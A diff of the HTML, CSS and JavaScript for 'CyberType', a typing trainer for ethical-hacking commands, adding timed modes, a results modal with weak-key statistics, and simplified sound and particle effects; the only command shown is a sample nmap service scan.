+  margin-top: 10px;
+  padding-top: 10px;
+  border-top: 1px solid var(--r-border);
+}
+.r-streak-label {
+  font-family: var(--font-r);
+  font-size: 11px;
+  color: var(--r-muted);
+  letter-spacing: 1px;
+  text-transform: uppercase;
+}
+.r-streak-val {
+  font-family: var(--font-r);
+  font-size: 14px;
+  color: var(--kali-cyan);
+  font-weight: 700;
+}
 
 /* TICKER AREA */
 .ticker-area {
-  min-height: 150px;
+  min-height: 145px;
   flex-shrink: 0;
   overflow: hidden;
   position: relative;
-  padding: 16px 0;
+  padding: 14px 0;
   border-bottom: 1px solid var(--r-border);
 }
 .ticker-card {
   position: absolute;
-  left: 20px; right: 20px;
-  background: rgba(18, 23, 34, 0.85);
+  left: 18px;
+  right: 18px;
+  background: rgba(18, 23, 34, 0.88);
   backdrop-filter: blur(10px);
-  border: 1px solid rgba(0,212,255,0.2);
-  border-top: 2px solid var(--kali-cyan); 
+  border: 1px solid rgba(0, 212, 255, 0.22);
+  border-top: 2px solid var(--kali-cyan);
   border-radius: 8px;
-  padding: 20px;
-  box-shadow: 0 10px 25px rgba(0,0,0,0.5);
+  padding: 16px;
   opacity: 0;
-  transform: translateY(20px);
+  transform: translateY(16px);
   transition: opacity 0.5s ease, transform 0.5s ease;
   pointer-events: none;
 }
 .ticker-card.visible { opacity: 1; transform: translateY(0); }
-.ticker-card.exit { opacity: 0; transform: translateY(-20px); }
+.ticker-card.exit { opacity: 0; transform: translateY(-16px); }
 .ticker-type {
-  font-family: var(--font-r); font-size: 9px; letter-spacing: 3px; text-transform: uppercase; margin-bottom: 12px; display: flex; align-items: center; gap: 8px; font-weight: 700;
+  font-family: var(--font-r);
+  font-size: 9px;
+  letter-spacing: 2.5px;
+  text-transform: uppercase;
+  margin-bottom: 8px;
+  display: flex;
+  align-items: center;
+  gap: 8px;
+  font-weight: 700;
 }
-.ticker-type.command  { color: var(--kali-green); text-shadow: 0 0 5px rgba(57,255,20,0.5);}
-.ticker-type.tip      { color: var(--kali-purple); text-shadow: 0 0 5px rgba(155,48,255,0.5);}
-.ticker-dot { width: 6px; height: 6px; border-radius: 50%; background: currentColor; flex-shrink: 0; box-shadow: 0 0 8px currentColor;}
+.ticker-type.command { color: var(--kali-green); }
+.ticker-type.tip { color: var(--kali-purple); }
+.ticker-dot { width: 6px; height: 6px; border-radius: 50%; background: currentColor; }
 .ticker-cmd {
-  font-family: var(--font-mono); font-size: 13px; color: var(--kali-white);
-  background: rgba(0,212,255,0.1); padding: 8px 12px; border-radius: 4px;
-  border-left: 3px solid var(--kali-cyan); word-break: break-all; line-height: 1.5; margin-bottom: 8px;
+  font-family: var(--font-mono);
+  font-size: 12px;
+  color: var(--kali-white);
+  background: rgba(0, 212, 255, 0.1);
+  padding: 6px 10px;
+  border-radius: 4px;
+  border-left: 3px solid var(--kali-cyan);
+  word-break: break-all;
+  line-height: 1.4;
+  margin-bottom: 6px;
 }
-.ticker-meaning { font-size: 12px; color: var(--r-muted); font-family: var(--font-r); line-height: 1.5; }
+.ticker-meaning {
+  font-size: 11px;
+  color: var(--r-muted);
+  font-family: var(--font-r);
+  line-height: 1.45;
+}
 
-/* THE NEW MOTIVATION SPACE (Fills the gap gracefully) */
+/* MOTIVATION SPACE */
 .motivation-space {
   flex: 1;
   display: flex;
   align-items: center;
   justify-content: center;
-  padding: 20px 30px;
-  position: relative;
+  padding: 16px 24px;
 }
 .mot-text {
   font-family: var(--font-r);
-  font-size: 15px;
+  font-size: 14px;
   color: var(--kali-cyan);
   text-align: center;
   line-height: 1.6;
   font-style: italic;
   opacity: 0;
-  transform: translateY(15px);
-  transition: opacity 1s ease, transform 1s ease;
-  text-shadow: 0 0 10px rgba(0, 212, 255, 0.4);
+  transform: translateY(12px);
+  transition: opacity 0.9s ease, transform 0.9s ease;
+  text-shadow: 0 0 10px rgba(0, 212, 255, 0.35);
 }
-.mot-text.visible {
-  opacity: 1;
-  transform: translateY(0);
-}
+.mot-text.visible { opacity: 1; transform: translateY(0); }
 
-/* History - Max 3 Items Space Allocation */
-.r-history { border-top: 1px solid var(--r-border); flex-shrink: 0; background: rgba(10, 13, 20, 0.85); backdrop-filter: blur(8px);}
-.r-history-hdr { padding: 10px 20px; background: rgba(0,0,0,0.4); font-family: var(--font-r); font-size: 10px; color: var(--kali-white); letter-spacing: 3px; text-transform: uppercase; border-bottom: 1px solid var(--r-border); font-weight: 700;}
-.r-history-list { padding: 4px 0; display: flex; flex-direction: column; }
-.r-history-item { display: flex; align-items: center; gap: 10px; padding: 12px 20px; border-bottom: 1px solid rgba(33,40,58,0.5); font-size: 12px; animation: fadeIn 0.25s ease; }
-@keyframes fadeIn { from{opacity:0} to{opacity:1} }
+/* HISTORY */
+.r-history {
+  border-top: 1px solid var(--r-border);
+  flex-shrink: 0;
+  background: rgba(10, 13, 20, 0.85);
+  backdrop-filter: blur(8px);
+}
+.r-history-hdr {
+  padding: 9px 20px;
+  background: rgba(0, 0, 0, 0.4);
+  font-family: var(--font-r);
+  font-size: 10px;
+  color: var(--kali-white);
+  letter-spacing: 3px;
+  text-transform: uppercase;
+  border-bottom: 1px solid var(--r-border);
+  font-weight: 700;
+}
+.r-history-list { display: flex; flex-direction: column; }
+.r-history-item {
+  display: flex;
+  align-items: center;
+  gap: 10px;
+  padding: 10px 20px;
+  border-bottom: 1px solid rgba(33, 40, 58, 0.5);
+  font-size: 12px;
+}
 .r-history-item:last-child { border-bottom: none; }
-.h-icon { font-size: 12px; font-weight: bold;}
-.h-cmd  { flex: 1; font-size: 11px; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; font-family: var(--font-mono);}
-.h-cat  { font-size: 10px; color: var(--r-muted); flex-shrink: 0; text-transform: uppercase; letter-spacing: 1px; font-family: var(--font-ui);}
-.r-history-item.h-correct .h-icon { color: var(--kali-green); text-shadow: 0 0 5px rgba(57,255,20,0.5);}
-.r-history-item.h-correct .h-cmd  { color: var(--kali-white); }
-.r-history-item.h-wrong .h-icon   { color: var(--kali-red); text-shadow: 0 0 5px rgba(255,0,60,0.5);}
-.r-history-item.h-wrong .h-cmd    { color: var(--r-muted); text-decoration: line-through;}
-.empty-history { padding: 25px 20px; text-align:center; color:var(--r-muted); font-family:var(--font-r); font-size:11px; letter-spacing: 1px;}
+.h-icon { font-size: 12px; font-weight: bold; }
+.h-cmd { flex: 1; font-size: 11px; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+.h-cat { font-size: 9px; color: var(--r-muted); text-transform: uppercase; letter-spacing: 1px; font-family: var(--font-ui); }
+.r-history-item.h-correct .h-icon { color: var(--kali-green); }
+.r-history-item.h-correct .h-cmd { color: var(--kali-white); }
+.r-history-item.h-wrong .h-icon { color: var(--kali-red); }
+.r-history-item.h-wrong .h-cmd { color: var(--r-muted); text-decoration: line-through; }
+.empty-history {
+  padding: 20px;
+  text-align: center;
+  color: var(--r-muted);
+  font-family: var(--font-r);
+  font-size: 11px;
+}
 
-/* BURST CANVAS */
-#burst-canvas { position:fixed; inset:0; pointer-events:none; z-index:500; }
+/* RESULTS MODAL */
+#results-modal {
+  position: fixed;
+  inset: 0;
+  background: rgba(5, 7, 13, 0.9);
+  backdrop-filter: blur(8px);
+  z-index: 900;
+  display: none;
+  align-items: center;
+  justify-content: center;
+  padding: 20px;
+}
+#results-modal.open { display: flex; }
+.modal-card {
+  width: 100%;
+  max-width: 660px;
+  background: linear-gradient(180deg, #111624, #0a0d16);
+  border: 1px solid rgba(0, 212, 255, 0.45);
+  border-radius: 10px;
+  padding: 24px;
+  box-shadow: 0 20px 60px rgba(0, 0, 0, 0.85);
+}
+.modal-title {
+  font-family: var(--font-ui);
+  font-size: 20px;
+  color: var(--kali-cyan);
+  letter-spacing: 3px;
+  margin-bottom: 4px;
+}
+.modal-sub {
+  font-size: 12px;
+  color: var(--kali-muted);
+  margin-bottom: 18px;
+}
+.modal-grid {
+  display: grid;
+  grid-template-columns: repeat(4, 1fr);
+  gap: 10px;
+  margin-bottom: 18px;
+}
+.modal-stat {
+  background: rgba(0, 0, 0, 0.35);
+  border: 1px solid rgba(0, 212, 255, 0.18);
+  border-radius: 6px;
+  padding: 12px;
+  text-align: center;
+}
+.modal-stat .k {
+  font-family: var(--font-ui);
+  font-size: 9px;
+  letter-spacing: 1.5px;
+  color: var(--kali-muted);
+  margin-bottom: 6px;
+}
+.modal-stat .v {
+  font-family: var(--font-ui);
+  font-size: 22px;
+  font-weight: 700;
+  color: var(--kali-white);
+}
+.weak-box {
+  background: rgba(255, 0, 60, 0.06);
+  border: 1px solid rgba(255, 0, 60, 0.28);
+  border-radius: 6px;
+  padding: 14px 16px;
+  margin-bottom: 20px;
+}
+.weak-title {
+  font-family: var(--font-ui);
+  font-size: 11px;
+  letter-spacing: 2px;
+  color: var(--kali-red);
+  margin-bottom: 10px;
+  text-transform: uppercase;
+}
+.weak-chips {
+  display: flex;
+  flex-wrap: wrap;
+  gap: 8px;
+}
+.weak-chip {
+  background: rgba(0, 0, 0, 0.45);
+  border: 1px solid rgba(255, 0, 60, 0.45);
+  color: var(--kali-white);
+  padding: 5px 10px;
+  border-radius: 4px;
+  font-size: 12px;
+}
+.modal-actions {
+  display: flex;
+  gap: 12px;
+  justify-content: flex-end;
+}
 
-/* CREDIT */
-.credit { position:fixed; bottom:8px; right:12px; font-family:var(--font-ui); font-size:10px; color:var(--kali-muted); letter-spacing:3px; z-index:20; text-shadow: 0 0 4px rgba(0,0,0,0.8);}
+#burst-canvas { position: fixed; inset: 0; pointer-events: none; z-index: 500; }
+.credit {
+  position: fixed;
+  bottom: 6px;
+  right: 12px;
+  font-family: var(--font-ui);
+  font-size: 9px;
+  color: var(--kali-muted);
+  letter-spacing: 2.5px;
+  z-index: 20;
+}
 
-::-webkit-scrollbar { width: 5px; }
-::-webkit-scrollbar-track { background: rgba(0,0,0,0.2); }
-::-webkit-scrollbar-thumb { background: rgba(0,212,255,0.4); border-radius: 4px; }
-::-webkit-scrollbar-thumb:hover { background: rgba(0,212,255,0.8); }
-
-@media (max-width:768px) {
-  #kali-panel { width: 100%; border-right: none;}
+@media (max-width: 900px) {
+  #kali-panel { width: 100%; border-right: none; }
   #right-panel { display: none; }
+  .modal-grid { grid-template-columns: repeat(2, 1fr); }
 }
 </style>
 </head>
@@ -438,99 +933,117 @@ body {
 
 <div id="welcome">
   <div class="welcome-logo">CYBER<em>TYPE</em></div>
-  <div class="welcome-sub">Ethical Hacking · Typing Trainer · by Agaba52</div>
+  <div class="welcome-sub">Ethical Hacking Command Trainer · by Agaba52</div>
   <div class="welcome-features">
-    <span class="feature-badge">🔊 Typing Sounds</span>
-    <span class="feature-badge">⚡ 290+ Real Commands</span>
-    <span class="feature-badge">🎯 6 Categories</span>
-    <span class="feature-badge">🔥 Streak Tracking</span>
-    <span class="feature-badge">💡 Motivation Intel</span>
+    <span class="feature-badge">⏱ 1 / 2 / 3 / 4 Min Modes</span>
+    <span class="feature-badge">⚡ 10FastFingers Command Stream</span>
+    <span class="feature-badge">📘 Live Command Intel</span>
+    <span class="feature-badge">🎯 Weak-Key Diagnostics</span>
+    <span class="feature-badge">🔊 Tactile Key Sounds</span>
   </div>
   <button class="welcome-start" onclick="startApp()">[ INITIALIZE ]</button>
   <div class="welcome-hint">Press any key to start</div>
 </div>
 
 <div id="layout">
-
   <div id="kali-panel">
     <div class="kali-header">
       <div class="logo">CYBER<span>TYPE</span></div>
-      
       <div class="hdr-right">
         <div class="status-dot" id="status-dot"></div>
-        <span id="session-info">ROOT@AGABA52 · SESSION ACTIVE</span>
+        <span id="session-info">AGABA52 · READY</span>
         <button class="sound-btn on" id="sound-btn" onclick="toggleSound()">🔊 ON</button>
       </div>
     </div>
 
     <div class="stats-bar">
+      <div class="stat-card timer">
+        <div class="stat-label">TIME LEFT</div>
+        <div class="stat-val" id="timer-val">01:00</div>
+      </div>
       <div class="stat-card green">
         <div class="stat-label">WPM</div>
         <div class="stat-val" id="wpm-val">0</div>
       </div>
       <div class="stat-card">
         <div class="stat-label">ACCURACY</div>
-        <div class="stat-val" id="acc-val">—</div>
-      </div>
-      <div class="stat-card red">
-        <div class="stat-label">ERRORS</div>
-        <div class="stat-val" id="err-val">0</div>
+        <div class="stat-val" id="acc-val">100%</div>
       </div>
       <div class="stat-card gold">
-        <div class="stat-label">CORRECT</div>
+        <div class="stat-label">CMDS DONE</div>
         <div class="stat-val" id="correct-val">0</div>
       </div>
       <div class="stat-card purple">
-        <div class="stat-label">SCORE</div>
-        <div class="stat-val" id="score-val">0</div>
+        <div class="stat-label">CPM</div>
+        <div class="stat-val" id="cpm-val">0</div>
       </div>
     </div>
 
-    <div class="cat-row">
-      <button class="cat-btn active" data-cat="all" onclick="setCategory('all',this)">ALL</button>
-      <button class="cat-btn" data-cat="linux" onclick="setCategory('linux',this)">LINUX</button>
-      <button class="cat-btn" data-cat="windows" onclick="setCategory('windows',this)">WINDOWS</button>
-      <button class="cat-btn" data-cat="network" onclick="setCategory('network',this)">NETWORK</button>
-      <button class="cat-btn" data-cat="pentest" onclick="setCategory('pentest',this)">PENTEST</button>
-      <button class="cat-btn" data-cat="forensics" onclick="setCategory('forensics',this)">FORENSICS</button>
-      <button class="skip-btn-k" onclick="skipCommand()">SKIP →</button>
+    <div class="controls-bar">
+      <div class="dur-group">
+        <span class="group-tag">TIME:</span>
+        <button class="dur-btn active" data-min="1" onclick="setDuration(1, this)">1 MIN</button>
+        <button class="dur-btn" data-min="2" onclick="setDuration(2, this)">2 MIN</button>
+        <button class="dur-btn" data-min="3" onclick="setDuration(3, this)">3 MIN</button>
+        <button class="dur-btn" data-min="4" onclick="setDuration(4, this)">4 MIN</button>
+      </div>
+
+      <div class="cat-row">
+        <button class="cat-btn active" data-cat="all" onclick="setCategory('all', this)">ALL</button>
+        <button class="cat-btn" data-cat="linux" onclick="setCategory('linux', this)">LINUX</button>
+        <button class="cat-btn" data-cat="windows" onclick="setCategory('windows', this)">WINDOWS</button>
+        <button class="cat-btn" data-cat="network" onclick="setCategory('network', this)">NETWORK</button>
+        <button class="cat-btn" data-cat="pentest" onclick="setCategory('pentest', this)">PENTEST</button>
+        <button class="cat-btn" data-cat="forensics" onclick="setCategory('forensics', this)">FORENSICS</button>
+        <button class="skip-btn-k" onclick="restartSession()">RESET ↻</button>
+      </div>
     </div>
 
-    <div class="progress-wrap"><div class="progress-fill" id="progress-fill"></div></div>
+    <div class="progress-wrap"><div class="progress-fill" id="timer-progress"></div></div>
 
     <div class="terminal-block" id="typing-card">
       <div class="terminal-header">
         <div class="term-dot r"></div>
         <div class="term-dot y"></div>
         <div class="term-dot g"></div>
-        <div class="term-title">CYBERTYPE TERMINAL · <span id="cmd-number">#001</span> · <span id="cat-badge-title">ALL</span></div>
+        <div class="term-title">COMMAND STREAM · <span id="stream-pos">CMD 1</span> · <span id="cat-badge-title">ALL</span></div>
       </div>
 
       <div class="meaning-section">
-        <div class="meaning-label">What this command does</div>
-        <div class="meaning-text" id="meaning-text">Loading...</div>
+        <div class="meaning-top">
+          <span class="meaning-label">Active Command Intel — What This Command Does</span>
+          <span class="active-cmd-pill" id="active-cmd-pill">nmap -sV -sC 10.10.10.15</span>
+        </div>
+        <div class="meaning-text" id="meaning-text">Loading command explanation...</div>
       </div>
 
       <div class="prompt-line">
-        <span class="prompt-user">root</span>
+        <span class="prompt-user">agaba52</span>
         <span style="color:var(--kali-white)">@</span>
-        <span class="prompt-host">Agaba52</span>
+        <span class="prompt-host">agalab</span>
         <span style="color:var(--kali-cyan)">:</span>
         <span class="prompt-path">~/tools</span>
-        <span class="prompt-hash">#</span>
+        <span class="prompt-hash">$</span>
       </div>
 
-      <div id="cmd-display"></div>
-
-      <input id="ghost-input" type="text" autocomplete="off" autocorrect="off" autocapitalize="off" spellcheck="false" oninput="handleInput()" onkeydown="handleKey(event)" />
-
-      <div class="progress-wrap" style="margin:0"><div class="progress-fill" id="progress-fill2"></div></div>
+      <div id="cmd-stream" onclick="focusInput()"></div>
 
       <div class="result-flash" id="result-flash"></div>
 
       <div class="input-wrap">
-        <span class="input-prompt">root@Agaba52:~#</span>
-        <span id="typing-hint-text" style="font-size:12px;color:var(--kali-muted); font-family: var(--font-r);">type command above · ESC/DEL to skip</span>
+        <span class="input-prompt">agaba52@agalab:~$</span>
+        <input
+          id="cmd-input"
+          type="text"
+          autocomplete="off"
+          autocorrect="off"
+          autocapitalize="off"
+          spellcheck="false"
+          placeholder="Type the highlighted command and press ENTER..."
+          oninput="handleInput()"
+          onkeydown="handleKey(event)"
+        />
+        <span class="input-hint">ENTER to submit · ESC to skip</span>
       </div>
     </div>
 
@@ -546,14 +1059,14 @@ body {
     </div>
 
     <div class="r-score-box">
-      <div class="r-score-label">Session Stats</div>
+      <div class="r-score-label">Live Benchmark</div>
       <div class="r-score-row">
         <div class="r-score-item">
           <div class="r-score-val good" id="r-wpm">0</div>
           <div class="r-score-lbl">WPM</div>
         </div>
         <div class="r-score-item">
-          <div class="r-score-val" id="r-acc">—</div>
+          <div class="r-score-val" id="r-acc">100%</div>
           <div class="r-score-lbl">ACC</div>
         </div>
         <div class="r-score-item">
@@ -565,7 +1078,7 @@ body {
         <span class="r-streak-fire">🔥</span>
         <span class="r-streak-label">Streak:</span>
         <span class="r-streak-val" id="r-streak">0</span>
-        <span class="r-streak-label" style="margin-left:auto">Attempted:</span>
+        <span class="r-streak-label" style="margin-left:auto">Submitted:</span>
         <span class="r-streak-val" id="r-attempted" style="color:var(--kali-cyan)">0</span>
       </div>
     </div>
@@ -574,7 +1087,7 @@ body {
       <div class="ticker-card" id="ticker-card-a"></div>
       <div class="ticker-card" id="ticker-card-b"></div>
     </div>
-    
+
     <div id="motivation-space" class="motivation-space">
       <div id="mot-text" class="mot-text"></div>
     </div>
@@ -582,11 +1095,46 @@ body {
     <div class="r-history">
       <div class="r-history-hdr">Recent Commands</div>
       <div class="r-history-list" id="r-history-list">
-        <div class="empty-history">// no commands yet</div>
+        <div class="empty-history">// no commands submitted yet</div>
       </div>
     </div>
   </div>
+</div>
 
+<!-- END-OF-TIMER RESULTS MODAL -->
+<div id="results-modal">
+  <div class="modal-card">
+    <div class="modal-title" id="modal-rank-title">SESSION COMPLETE · SOC ANALYST</div>
+    <div class="modal-sub" id="modal-summary-sub">Standard 5-keystroke WPM & command accuracy breakdown</div>
+
+    <div class="modal-grid">
+      <div class="modal-stat">
+        <div class="k">NET WPM</div>
+        <div class="v" id="res-wpm">0</div>
+      </div>
+      <div class="modal-stat">
+        <div class="k">ACCURACY</div>
+        <div class="v" id="res-acc">0%</div>
+      </div>
+      <div class="modal-stat">
+        <div class="k">CMDS / MIN</div>
+        <div class="v" id="res-cpm">0</div>
+      </div>
+      <div class="modal-stat">
+        <div class="k">RIGHT / WRONG</div>
+        <div class="v" id="res-rw">0 / 0</div>
+      </div>
+    </div>
+
+    <div class="weak-box">
+      <div class="weak-title">Weak Keys & Characters to Drill</div>
+      <div class="weak-chips" id="res-weak-keys"></div>
+    </div>
+
+    <div class="modal-actions">
+      <button class="cat-btn active" onclick="closeModalAndRestart()">RUN AGAIN</button>
+    </div>
+  </div>
 </div>
 
 <div class="credit">BY AGABA52 · KAMPALA, UG</div>
@@ -599,66 +1147,65 @@ const AudioCtx = window.AudioContext || window.webkitAudioContext;
 let actx = null;
 let soundOn = true;
 
-function getAudioCtx() { if (!actx) actx = new AudioCtx(); return actx; }
+function getAudioCtx() {
+  if (!actx) actx = new AudioCtx();
+  return actx;
+}
 
 function playCorrect() {
   if (!soundOn) return;
-  const ctx = getAudioCtx(); const t = ctx.currentTime;
-  const buf = ctx.createBuffer(1, ctx.sampleRate * 0.08, ctx.sampleRate);
+  const ctx = getAudioCtx();
+  const t = ctx.currentTime;
+  const buf = ctx.createBuffer(1, ctx.sampleRate * 0.06, ctx.sampleRate);
   const data = buf.getChannelData(0);
-  for (let i = 0; i < data.length; i++) data[i] = (Math.random()*2-1)*Math.pow(1-i/data.length,3);
-  const src = ctx.createBufferSource(); src.buffer = buf;
-  const hp = ctx.createBiquadFilter(); hp.type='bandpass'; hp.frequency.value=2500; hp.Q.value=0.8;
-  const gain = ctx.createGain(); gain.gain.setValueAtTime(0.3,t); gain.gain.exponentialRampToValueAtTime(0.001,t+0.08);
-  src.connect(hp); hp.connect(gain); gain.connect(ctx.destination); src.start(t);
-  const osc = ctx.createOscillator(); const g2 = ctx.createGain();
-  osc.type='sine'; osc.frequency.setValueAtTime(180,t); osc.frequency.exponentialRampToValueAtTime(60,t+0.05);
-  g2.gain.setValueAtTime(0.15,t); g2.gain.exponentialRampToValueAtTime(0.001,t+0.06);
-  osc.connect(g2); g2.connect(ctx.destination); osc.start(t); osc.stop(t+0.06);
+  for (let i = 0; i < data.length; i++) data[i] = (Math.random() * 2 - 1) * Math.pow(1 - i / data.length, 3);
+  const src = ctx.createBufferSource();
+  src.buffer = buf;
+  const hp = ctx.createBiquadFilter();
+  hp.type = 'bandpass';
+  hp.frequency.value = 2600;
+  hp.Q.value = 0.9;
+  const gain = ctx.createGain();
+  gain.gain.setValueAtTime(0.24, t);
+  gain.gain.exponentialRampToValueAtTime(0.001, t + 0.06);
+  src.connect(hp);
+  hp.connect(gain);
+  gain.connect(ctx.destination);
+  src.start(t);
 }
 
 function playSuccess() {
   if (!soundOn) return;
   const ctx = getAudioCtx();
-  for (let c=0; c<6; c++) {
-    const t = ctx.currentTime+c*0.12+Math.random()*0.04;
-    const buf = ctx.createBuffer(1,ctx.sampleRate*0.1,ctx.sampleRate);
-    const data = buf.getChannelData(0);
-    for (let i=0;i<data.length;i++) data[i]=(Math.random()*2-1)*Math.pow(1-i/data.length,2);
-    const src = ctx.createBufferSource(); src.buffer=buf;
-    const bp = ctx.createBiquadFilter(); bp.type='bandpass'; bp.frequency.value=1200+Math.random()*400; bp.Q.value=0.6;
-    const gain = ctx.createGain(); const vol=c<3?0.12+c*0.05:0.25-(c-3)*0.06;
-    gain.gain.setValueAtTime(vol,t); gain.gain.exponentialRampToValueAtTime(0.001,t+0.1);
-    src.connect(bp); bp.connect(gain); gain.connect(ctx.destination); src.start(t);
-  }
-  const osc=ctx.createOscillator(); const g=ctx.createGain();
-  osc.type='sine'; osc.frequency.setValueAtTime(600,ctx.currentTime+0.1); osc.frequency.exponentialRampToValueAtTime(1200,ctx.currentTime+0.5);
-  g.gain.setValueAtTime(0.1,ctx.currentTime+0.1); g.gain.exponentialRampToValueAtTime(0.001,ctx.currentTime+0.6);
-  osc.connect(g); g.connect(ctx.destination); osc.start(ctx.currentTime+0.1); osc.stop(ctx.currentTime+0.65);
+  const t = ctx.currentTime;
+  const osc = ctx.createOscillator();
+  const g = ctx.createGain();
+  osc.type = 'sine';
+  osc.frequency.setValueAtTime(520, t);
+  osc.frequency.exponentialRampToValueAtTime(1040, t + 0.22);
+  g.gain.setValueAtTime(0.14, t);
+  g.gain.exponentialRampToValueAtTime(0.001, t + 0.25);
+  osc.connect(g);
+  g.connect(ctx.destination);
+  osc.start(t);
+  osc.stop(t + 0.26);
 }
 
 function playWrong() {
   if (!soundOn) return;
-  const ctx=getAudioCtx(); const t=ctx.currentTime;
-  const osc=ctx.createOscillator(); const gain=ctx.createGain();
-  osc.type='sine'; osc.frequency.setValueAtTime(480,t); osc.frequency.exponentialRampToValueAtTime(160,t+0.3);
-  gain.gain.setValueAtTime(0.18,t); gain.gain.exponentialRampToValueAtTime(0.001,t+0.35);
-  osc.connect(gain); gain.connect(ctx.destination); osc.start(t); osc.stop(t+0.4);
-  const lfo=ctx.createOscillator(); const lfoG=ctx.createGain();
-  lfo.frequency.value=8; lfoG.gain.value=16; lfo.connect(lfoG); lfoG.connect(osc.frequency);
-  lfo.start(t); lfo.stop(t+0.4);
-}
-
-function playFail() {
-  if (!soundOn) return;
-  const ctx=getAudioCtx(); const t=ctx.currentTime;
-  const osc=ctx.createOscillator(); const gain=ctx.createGain();
-  osc.type='sine'; osc.frequency.setValueAtTime(550,t); osc.frequency.exponentialRampToValueAtTime(110,t+0.6);
-  gain.gain.setValueAtTime(0.2,t); gain.gain.exponentialRampToValueAtTime(0.001,t+0.65);
-  osc.connect(gain); gain.connect(ctx.destination); osc.start(t); osc.stop(t+0.7);
-  const lfo=ctx.createOscillator(); const lfoG=ctx.createGain();
-  lfo.frequency.value=6; lfoG.gain.value=22; lfo.connect(lfoG); lfoG.connect(osc.frequency);
-  lfo.start(t); lfo.stop(t+0.7);
+  const ctx = getAudioCtx();
+  const t = ctx.currentTime;
+  const osc = ctx.createOscillator();
+  const gain = ctx.createGain();
+  osc.type = 'sawtooth';
+  osc.frequency.setValueAtTime(220, t);
+  osc.frequency.exponentialRampToValueAtTime(110, t + 0.14);
+  gain.gain.setValueAtTime(0.11, t);
+  gain.gain.exponentialRampToValueAtTime(0.001, t + 0.15);
+  osc.connect(gain);
+  gain.connect(ctx.destination);
+  osc.start(t);
+  osc.stop(t + 0.16);
 }
 
 function toggleSound() {
@@ -674,933 +1221,709 @@ function toggleSound() {
 const burstCanvas = document.getElementById('burst-canvas');
 const bctx = burstCanvas.getContext('2d');
 let particles = [];
-function resizeBurst() { burstCanvas.width=window.innerWidth; burstCanvas.height=window.innerHeight; }
-resizeBurst(); window.addEventListener('resize',resizeBurst);
+function resizeBurst() {
+  burstCanvas.width = window.innerWidth;
+  burstCanvas.height = window.innerHeight;
+}
+resizeBurst();
+window.addEventListener('resize', resizeBurst);
 
-function spawnBurst(x,y) {
-  const colors=['#00d4ff','#ffffff','#39ff14','#00d4ff']; 
-  for (let i=0;i<24;i++) {
-    const angle=(Math.PI*2*i)/24+Math.random()*0.3;
-    const speed=2+Math.random()*5;
-    particles.push({x,y,vx:Math.cos(angle)*speed,vy:Math.sin(angle)*speed-2,life:1,decay:0.022+Math.random()*0.018,size:3+Math.random()*4,color:colors[Math.floor(Math.random()*colors.length)]});
+function spawnBurst(x, y) {
+  const colors = ['#00d4ff', '#ffffff', '#39ff14'];
+  for (let i = 0; i < 20; i++) {
+    const angle = (Math.PI * 2 * i) / 20 + Math.random() * 0.25;
+    const speed = 2 + Math.random() * 4;
+    particles.push({
+      x, y,
+      vx: Math.cos(angle) * speed,
+      vy: Math.sin(angle) * speed - 1.5,
+      life: 1,
+      decay: 0.025 + Math.random() * 0.015,
+      size: 3 + Math.random() * 3,
+      color: colors[i % colors.length]
+    });
   }
 }
 function animateBurst() {
-  bctx.clearRect(0,0,burstCanvas.width,burstCanvas.height);
-  particles=particles.filter(p=>p.life>0);
+  bctx.clearRect(0, 0, burstCanvas.width, burstCanvas.height);
+  particles = particles.filter(p => p.life > 0);
   for (const p of particles) {
-    bctx.beginPath(); bctx.arc(p.x,p.y,p.size*p.life,0,Math.PI*2);
-    let hex = p.color.replace('#', '');
-    let r = parseInt(hex.substring(0, 2), 16);
-    let g = parseInt(hex.substring(2, 4), 16);
-    let b = parseInt(hex.substring(4, 6), 16);
-    bctx.fillStyle = `rgba(${r},${g},${b},${p.life})`;
-    bctx.fill(); p.x+=p.vx; p.y+=p.vy; p.vy+=0.15; p.life-=p.decay;
+    bctx.beginPath();
+    bctx.arc(p.x, p.y, p.size * p.life, 0, Math.PI * 2);
+    bctx.globalAlpha = p.life;
+    bctx.fillStyle = p.color;
+    bctx.fill();
+    p.x += p.vx;
+    p.y += p.vy;
+    p.vy += 0.14;
+    p.life -= p.decay;
   }
+  bctx.globalAlpha = 1;
   requestAnimationFrame(animateBurst);
 }
 animateBurst();
 
 // ═══════════════════════════════════════════════
-// LEFT BACKGROUND CANVAS
+// LEFT & RIGHT BACKGROUND CANVASES
 // ═══════════════════════════════════════════════
 const bgCanvas = document.getElementById('bg-canvas');
 const bgCtx = bgCanvas.getContext('2d');
-let bubbles=[];
-function resizeBg() { bgCanvas.width=window.innerWidth; bgCanvas.height=window.innerHeight; }
-resizeBg(); window.addEventListener('resize',resizeBg);
+let bubbles = [];
+function resizeBg() { bgCanvas.width = window.innerWidth; bgCanvas.height = window.innerHeight; }
+resizeBg();
+window.addEventListener('resize', resizeBg);
 
-function makeBubble() {
-  const colors=['#2657eb','#00d4ff','#00d4ff','#ffffff']; 
+setInterval(() => {
   const maxX = bgCanvas.width * 0.7;
   bubbles.push({
-    x:Math.random()*maxX, y:bgCanvas.height+30,
-    r:2+Math.random()*10, speed:0.5+Math.random()*1.5, drift:(Math.random()-0.5)*0.5,
-    color:colors[Math.floor(Math.random()*colors.length)], alpha:0.04+Math.random()*0.1
+    x: Math.random() * maxX,
+    y: bgCanvas.height + 20,
+    r: 2 + Math.random() * 8,
+    speed: 0.5 + Math.random() * 1.2,
+    drift: (Math.random() - 0.5) * 0.5,
+    alpha: 0.04 + Math.random() * 0.08
   });
-}
-setInterval(makeBubble,110);
+}, 140);
 
-let scanY=0;
+let scanY = 0;
 function drawBg() {
-  const ctx=bgCtx; ctx.clearRect(0,0,bgCanvas.width,bgCanvas.height);
-  const W=bgCanvas.width*0.7; const H=bgCanvas.height;
-  ctx.strokeStyle='#00d4ff'; ctx.lineWidth=0.5; ctx.globalAlpha=0.03;
-  const gs=50;
-  for(let x=0;x<W;x+=gs){ctx.beginPath();ctx.moveTo(x,0);ctx.lineTo(x,H);ctx.stroke()}
-  for(let y=0;y<H;y+=gs){ctx.beginPath();ctx.moveTo(0,y);ctx.lineTo(W,y);ctx.stroke()}
-  ctx.globalAlpha=0.05; ctx.fillStyle='#00d4ff'; ctx.fillRect(0,scanY,W,2);
-  scanY=(scanY+1.1)%H;
-  ctx.globalAlpha=1;
-  for(let i=bubbles.length-1;i>=0;i--) {
-    const b=bubbles[i];
-    ctx.beginPath(); ctx.arc(b.x,b.y,b.r,0,Math.PI*2);
